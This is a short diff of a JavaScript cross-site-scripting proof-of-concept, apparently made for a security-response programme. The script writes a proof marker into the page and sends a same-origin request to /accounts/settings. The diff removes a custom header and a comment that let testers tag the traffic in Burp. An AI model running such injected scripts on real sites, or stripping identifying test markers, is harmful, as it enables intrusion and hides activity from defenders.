@@ -22,13 +22,12 @@
     d.textContent = '[USRC PoC] ' + proof;
     if (document.body) document.body.appendChild(d);
 
-    // 只读回显: 便于在 Burp 历史里按 X-UeBi-Test: usrc-recon-xss-exec 过滤定位
+   
     try {
       fetch('/accounts/settings', {
         method: 'GET',
         credentials: 'omit',
-        cache: 'no-store',
-        headers: { 'X-UeBi-Test': 'usrc-recon-xss-exec' }
+        cache: 'no-store'
       }).then(function (r) {
         window.__USRC_POC_BEACON = 'HTTP ' + r.status;
       }).catch(function (e) {
